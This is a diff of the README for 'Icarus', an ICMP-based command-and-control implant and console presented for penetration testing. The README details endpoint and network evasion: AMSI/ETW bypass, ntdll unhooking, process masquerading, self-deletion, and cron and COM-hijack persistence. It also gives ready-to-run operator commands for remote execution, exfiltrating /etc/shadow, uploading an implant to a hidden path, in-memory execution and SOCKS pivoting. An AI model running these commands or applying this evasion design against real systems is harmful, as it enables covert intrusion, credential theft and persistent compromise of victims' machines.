@@ -1,224 +1,237 @@
-# Icarus
+<p align="center">
+  <img src="assets/icarus.png" alt="Icarus" width="700"/>
+</p>
 
-ICMP-based C2 implant. All traffic hides inside standard ping packets — no TCP, no UDP, no DNS. Designed to bypass NGFW deep packet inspection (Palo Alto, Fortinet, Check Point).
+<p align="center">
+  <img src="https://img.shields.io/badge/language-C-brightgreen?style=flat-square"/>
+  <img src="https://img.shields.io/badge/version-2.0-green?style=flat-square"/>
+  <img src="https://img.shields.io/badge/license-MIT-yellow?style=flat-square"/>
+  <img src="https://img.shields.io/badge/protocol-ICMP-blue?style=flat-square"/>
+</p>
 
-**For authorized penetration testing only.**
+<p align="center">
+  <b>Full-spectrum ICMP C2 framework — steganographic covert channel, encrypted bidirectional shell, TCP tunneling, SOCKS5 proxy, multi-hop relay.</b><br>
+  <sub>For authorized penetration testing and security research only.</sub>
+</p>
 
 ---
+
+## Overview
+
+Icarus is a pure-ICMP command and control framework. All communications are hidden inside standard ICMP Echo Request/Reply packets — no TCP, no UDP, no DNS. The implant and console maintain a 1:1 request/reply ratio with 56-byte payloads, making traffic indistinguishable from normal pings to firewalls, NAT devices, and deep packet inspection engines.
+
+Key properties:
+
+- **Pure ICMP** -- no fallback protocol, no side channels, nothing but ping
+- **Steganographic mode** -- data encoded in naturally variable ICMP fields (LSB-2 of timestamps), invisible to DPI
+- **AES-256-GCM + X25519 ECDH** -- per-packet encryption with ephemeral key exchange and automatic session key rotation
+- **Single-file implant** -- 2400+ lines of C, zero external dependencies at runtime
+- **Cross-platform** -- Linux (x86_64, ARM, AARCH64, MIPS, i686), Windows (x64, x86), macOS
+- **Polymorphic builds** -- every compiled binary has a unique hash
 
 ## Architecture
 
 ```
-implant/
-  icarus.c       Single-file C implant (2400+ lines)
-  build.py       Polymorphic build system
-  Makefile       Quick build
-
-console/
-  daedalus.py    Python C2 console (1000+ lines)
+ ┌─────────────────────────────────────────────────────────────────┐
+ │                        OPERATOR MACHINE                        │
+ │                                                                │
+ │   daedalus.py ──── ICMP Echo Request ────────────────────┐     │
+ │       ▲                                                  │     │
+ │       │                                                  ▼     │
+ │       └──── ICMP Echo Reply ◄───────────────────── [ NGFW / DPI ]
+ │                                                          │     │
+ │   Modes:                                                 │     │
+ │     fast  ── AES-256-GCM encrypted payload               │     │
+ │     ghost ── LSB-2 steganography in variable fields      │     │
+ └──────────────────────────────────────────────────────────┘     │
+                                                                  │
+                          Standard ICMP ping traffic              │
+                          56-byte payloads, 1:1 ratio             │
+                                                                  │
+ ┌──────────────────────────────────────────────────────────────┐ │
+ │                        TARGET MACHINE                        │ │
+ │                                                              │ │
+ │   icarus ◄─────────────────────────────────────────────────┘ │
+ │     │                                                        │
+ │     ├── Shell execution (exec, memexec)                      │
+ │     ├── File transfer (upload, download)                     │
+ │     ├── TCP tunnel ── 8 multiplexed channels via ICMP        │
+ │     ├── SOCKS5 proxy ── full network pivot                   │
+ │     ├── Multi-hop relay ── chain through multiple implants   │
+ │     └── Self-destruct ── wipe persistence + binary + keys    │
+ │                                                              │
+ │   Persistence:                                               │
+ │     Linux   ── hidden binary + cron @reboot                  │
+ │     Windows ── COM CLSID hijack + OneDrive drop path         │
+ └──────────────────────────────────────────────────────────────┘
 ```
 
-**Icarus** (implant) listens for ICMP Echo Requests, decrypts commands, executes them, and returns output in ICMP Echo Replies. 1:1 request/reply ratio — indistinguishable from normal pings.
+## Features
 
-**Daedalus** (console) sends encrypted commands and reassembles chunked output. Interactive shell, file transfer, TCP tunneling, SOCKS5 proxy.
+### Covert Channel
 
----
+- 56-byte ICMP payloads matching standard Linux `ping` size
+- 1:1 Echo Request/Reply ratio -- NAT and stateful firewall transparent
+- Kernel ICMP reply suppression -- implant crafts manual replies
+- Decoy pings to 8.8.8.8, 1.1.1.1, 9.9.9.9 to blend with baseline traffic
+- All strings XOR-encoded at compile time -- nothing visible to `strings`
+
+### Operating Modes
+
+| Mode | Transport | Throughput | DPI Visibility |
+|------|-----------|------------|----------------|
+| **fast** | AES-256-GCM encrypted ICMP payload | ~10 B/s | Encrypted blob in ping (unusual under deep analysis) |
+| **ghost** | LSB-2 steganography in timestamp fields | ~4 B/s | Statistically indistinguishable from real pings |
+
+### Crypto
+
+- **PBKDF2-SHA256** -- 600,000 iterations for initial key derivation
+- **AES-256-GCM** -- per-packet random salt + IV, authenticated encryption
+- **X25519 ECDH** -- ephemeral key exchange, forward secrecy
+- **Session key ratchet** -- SHA-256 based rotation every 256 packets
+- **Memory hygiene** -- keys wiped after each operation, DPAPI sleep encryption on Windows
+
+### Commands
+
+| Verb | Description |
+|------|-------------|
+| `exec` | Execute command, receive chunked output |
+| `upload` / `download` | Bidirectional file transfer |
+| `memexec` | In-memory binary execution (no disk artifact) |
+| `tunnel` | TCP tunnel through ICMP (8 multiplexed channels) |
+| `socks` | SOCKS5 proxy for full network pivot |
+| `relay` | Multi-hop relay through chained implants |
+| `sleep` / `wake` | Dormant mode toggle |
+| `selfdestruct` | Wipe persistence, binary, keys, and exit |
+
+### Evasion -- Linux
+
+- **Double-fork daemonization** -- detaches from terminal, new session via setsid
+- **Process masquerade** -- renames to `kworker/0:1`, `migration/0`, `ksoftirqd/0`
+- **Self-delete** -- unlinks binary via `/proc/self/exe` after launch
+- **Cron persistence** -- hidden path + `@reboot` entry
+- **Decoy functions** -- fake PAM hijack, kernel memory read, netfilter hook, eBPF loader behind opaque predicates
+- **Anti-debug** -- TracerPid check, ptrace self-attach, LD_PRELOAD detection, timing-based single-step detection
+- **Sandbox scoring** -- CPU count, RAM, disk size, hashed analysis tool names, dormant on suspicious environment
+
+### Evasion -- Windows
+
+- **Dynamic API resolution** -- PE export table walk with djb2 hashing, clean IAT
+- **ntdll unhooking** -- SEC_IMAGE remap of clean `.text` from System32
+- **Indirect syscalls** -- SSN extraction from clean ntdll + `syscall;ret` gadget in loaded ntdll, return address passes CIG validation
+- **Hardware breakpoint AMSI/ETW bypass** -- VEH handler on DR0/DR1, patchless, invisible to integrity checks
+- **Memory-patch fallback** -- `xor eax,eax; ret` via indirect syscall NtProtectVirtualMemory
+- **DPAPI sleep encryption** -- CryptProtectMemory/CryptUnprotectMemory on session keys during sleep
+- **Thread pool execution** -- listener runs in `TppWorkerThread` context, natural call stack under EDR inspection
+- **COM CLSID hijack** -- silent persistence, no Sysmon Event 1, no command-line logging
+- **Realistic drop path** -- `%LOCALAPPDATA%\Microsoft\OneDrive\OneDriveSync.exe`
+- **Enhanced sandbox detection** -- VM driver artifacts, timing checks, registry VM keys, recent user activity heuristic
+- **NtQueryInformationProcess** -- debugger detection via ProcessDebugPort
 
 ## Build
 
-### Polymorphic build (recommended)
-
-Each binary is unique: randomized XOR key, re-encoded string tables, junk section, unique hash.
+Requirements: `gcc`, `libssl-dev`, `python3`. Cross-compilation requires the appropriate toolchain (`aarch64-linux-gnu-gcc`, `x86_64-w64-mingw32-gcc`, etc.).
 
 ```bash
 cd implant
+
+# Polymorphic build (recommended — unique binary each time)
 python3 build.py                                # Linux x86_64
 python3 build.py --arch aarch64                  # Linux ARM64
-python3 build.py --arch arm                      # Linux ARM
-python3 build.py --target windows                # Windows x64 (mingw)
+python3 build.py --arch arm                      # Linux ARMhf
+python3 build.py --arch mips                     # Linux MIPS
+python3 build.py --target windows                # Windows x64
 python3 build.py --target windows --arch i686    # Windows x86
 python3 build.py --all                           # All available targets
-python3 build.py --debug                         # Debug build (no strip)
-```
 
-Supported architectures: `x86_64`, `i686`, `arm`, `aarch64`, `mips`, `mipsel`.
-
-### Quick build
-
-```bash
-cd implant
+# Quick build
 make            # Linux native, stripped
 make debug      # With symbols
 ```
 
-Requires: `gcc`, `libssl-dev`.
-
-### Console
+Console:
 
 ```bash
 pip install cryptography
 ```
 
----
-
 ## Usage
 
-### Deploy
+### Implant
 
-```bash
-# Pipe key — no trace in history/ps/auditd
-echo -n "mykey" | sudo ./icarus
+```
+Usage: sudo ./icarus [-d] [-k <key>]
 
-# Interactive — prompts, no echo
-sudo ./icarus
-
-# Debug mode
-sudo ./icarus -d -k mykey
+  -k <key>    Shared secret (if omitted, reads from stdin with no echo)
+  -d          Debug mode (foreground, stderr output)
 ```
 
-The key is never hardcoded. The implant daemonizes, renames its process, self-deletes the binary from disk, and persists.
-
-### Commands
+Deploy with no trace:
 
 ```bash
-# Remote execution
-sudo python3 daedalus.py <target> -k <key> exec "id"
-sudo python3 daedalus.py <target> -k <key> exec "cat /etc/shadow"
+echo -n "mykey" | sudo ./icarus
+```
+
+### Console
+
+```
+Usage: sudo python3 daedalus.py <target> -k <key> [-m fast|ghost] <command> [args]
+```
+
+Examples:
+
+```bash
+# Shell
+sudo python3 daedalus.py 10.0.0.5 -k mykey exec "id && uname -a"
 
 # File transfer
-sudo python3 daedalus.py <target> -k <key> upload local.bin /tmp/remote.bin
-sudo python3 daedalus.py <target> -k <key> download /etc/passwd ./loot.txt
+sudo python3 daedalus.py 10.0.0.5 -k mykey download /etc/shadow ./shadow.txt
+sudo python3 daedalus.py 10.0.0.5 -k mykey upload implant.elf /tmp/.update
 
-# In-memory execution (no file on disk)
-sudo python3 daedalus.py <target> -k <key> memexec ./payload.elf
+# In-memory execution
+sudo python3 daedalus.py 10.0.0.5 -k mykey memexec ./payload.elf
 
-# TCP tunnel through ICMP
-sudo python3 daedalus.py <target> -k <key> tunnel 10.0.0.5:22 8022
-# Then: ssh user@127.0.0.1 -p 8022
+# TCP tunnel (SSH over ICMP)
+sudo python3 daedalus.py 10.0.0.5 -k mykey tunnel 192.168.1.1:22 8022
+ssh user@127.0.0.1 -p 8022
 
-# SOCKS5 proxy through ICMP
-sudo python3 daedalus.py <target> -k <key> socks 1080
-# Then: proxychains nmap 10.0.0.0/24
+# SOCKS5 pivot
+sudo python3 daedalus.py 10.0.0.5 -k mykey socks 1080
+proxychains nmap -sT 192.168.1.0/24
 
-# Multi-hop relay
-sudo python3 daedalus.py <target> -k <key> relay 10.0.0.5
+# Multi-hop
+sudo python3 daedalus.py 10.0.0.5 -k mykey relay 10.0.0.10
 
-# Sleep / wake / kill
-sudo python3 daedalus.py <target> -k <key> sleep
-sudo python3 daedalus.py <target> -k <key> wake
-sudo python3 daedalus.py <target> -k <key> selfdestruct
+# Ghost mode (steganography)
+sudo python3 daedalus.py 10.0.0.5 -k mykey -m ghost exec "whoami"
+
+# Lifecycle
+sudo python3 daedalus.py 10.0.0.5 -k mykey sleep
+sudo python3 daedalus.py 10.0.0.5 -k mykey wake
+sudo python3 daedalus.py 10.0.0.5 -k mykey selfdestruct
 ```
 
-### Ghost mode (steganography)
+## Files
 
-Data hidden in naturally variable ICMP fields (timestamp LSBs). No encrypted payload visible — DPI sees normal pings.
-
-```bash
-sudo python3 daedalus.py <target> -k <key> -m ghost exec "whoami"
-```
-
-4 bytes/packet via LSB-2 encoding with keystream whitening. Slower, but invisible to deep packet inspection.
-
----
-
-## Protocol
-
-56-byte ICMP payloads (standard Linux ping size). Each packet: `[verb 1B][length 1B][data 10B]` encrypted with AES-256-GCM, padded with random bytes.
-
-| Verb | Direction | Description |
-|------|-----------|-------------|
-| `E` | C2 → implant | Command chunk (10B segments) |
-| `R` | C2 → implant | Execute assembled command |
-| `P` | C2 → implant | Poll for output |
-| `D` | C2 → implant | Download file from target |
-| `U` | C2 → implant | Upload file chunk |
-| `X` | C2 → implant | Upload end |
-| `M` | C2 → implant | In-memory execute |
-| `T` | C2 → implant | Open TCP tunnel |
-| `F` | C2 → implant | Forward tunnel data |
-| `C` | C2 → implant | Close tunnel channel |
-| `Y` | C2 → implant | Set relay hop |
-| `Z` | C2 → implant | Remove relay hop |
-| `S`/`W` | C2 → implant | Sleep / Wake |
-| `H` | C2 → implant | Hello (handshake) |
-| `A` | C2 → implant | Activate ECDH session |
-| `K` | C2 → implant | Self-destruct |
-
-Reply codes: `0x81` (data), `0x82` (EOF), `0x83` (idle).
-
----
-
-## Crypto
-
-| Layer | Detail |
-|-------|--------|
-| Key derivation | PBKDF2-SHA256, 600k iterations |
-| Symmetric | AES-256-GCM, per-packet random salt + IV |
-| Key exchange | X25519 ECDH ephemeral |
-| Session keys | SHA-256 ratchet, rotation every 256 packets |
-| Memory | Keys wiped after each operation, DPAPI sleep encryption (Windows) |
-
----
-
-## Evasion
-
-### Network (DPI)
-
-- 56-byte standard ping payloads, 1:1 request/reply ratio
-- ICMP steganography (ghost mode): data in LSB-2 of variable fields
-- Decoy pings to 8.8.8.8, 1.1.1.1, 9.9.9.9
-- All strings XOR-encoded — nothing in cleartext
-- Kernel ICMP reply suppression, manual reply to all pings
-
-### Linux endpoint
-
-- Double-fork daemonization + setsid
-- Process masquerade: `kworker/0:1`, `migration/0`, `ksoftirqd/0`
-- Self-delete via `/proc/self/exe` + unlink
-- Persistence: hidden path + cron @reboot
-- Decoy functions behind opaque predicates (fake PAM hijack, eBPF loader, etc.)
-- Anti-analysis: TracerPid, ptrace self-attach, LD_PRELOAD detection, timing checks
-- Sandbox scoring: CPU/RAM/disk heuristics, analysis tool detection (hashed names)
-
-### Windows endpoint
-
-- Dynamic API resolution via PE export table walk (djb2 hashing, clean IAT)
-- ntdll unhooking via SEC_IMAGE remap + indirect syscalls
-- Indirect syscalls: SSN extraction + `syscall;ret` gadget in ntdll (bypasses CIG)
-- Hardware breakpoint AMSI/ETW bypass (patchless, VEH on DR0/DR1)
-- Memory-patch fallback via indirect syscall NtProtectVirtualMemory
-- DPAPI sleep encryption (CryptProtectMemory/CryptUnprotectMemory)
-- Thread pool execution (natural `TppWorkerThread` call stack)
-- COM CLSID hijack persistence (no Sysmon Event 1, no command-line logging)
-- Drop path: `%LOCALAPPDATA%\Microsoft\OneDrive\OneDriveSync.exe`
-- Enhanced sandbox detection: VM drivers, timing, registry, user activity
-- NtQueryInformationProcess debug detection
-
-### Polymorphic builds
-
-- Random XOR key per build
-- Re-encoded string tables
-- Junk section with random data
-- Unique hash — no two binaries match
-
----
+| File | Description |
+|------|-------------|
+| `implant/icarus.c` | Single-file C implant (2400+ lines) |
+| `implant/build.py` | Polymorphic build system with multi-arch cross-compilation |
+| `implant/Makefile` | Quick native build |
+| `console/daedalus.py` | Python C2 console with interactive shell |
 
 ## Platforms
 
-| Platform | Status |
-|----------|--------|
-| Linux x86_64 | Full |
-| Linux ARM/AARCH64 | Cross-compile ready |
-| Linux MIPS/MIPSEL | Cross-compile ready |
-| Linux i686 | Cross-compile ready |
-| Windows x64 | Full (EDR evasion, persistence, DPAPI) |
-| Windows x86 | Cross-compile ready |
-| macOS | Basic (listener, crypto) |
+| Platform | Arch | Status |
+|----------|------|--------|
+| Linux | x86_64 | Full feature set |
+| Linux | i686, ARM, AARCH64, MIPS, MIPSEL | Cross-compile ready |
+| Windows | x64 | Full (EDR evasion, indirect syscalls, DPAPI, COM persistence) |
+| Windows | x86 | Cross-compile ready |
+| macOS | x86_64 / ARM64 | Basic (listener, crypto) |
 
----
+## Legal
 
-## Disclaimer
-
-This tool is for authorized security testing and research only. Unauthorized use on systems you do not own or have explicit permission to test is illegal.
+This tool is intended for authorized penetration testing, red team operations, and security research only. You are responsible for ensuring you have proper authorization before using this tool against any system. Unauthorized access to computer systems is illegal.
 
 License: MIT
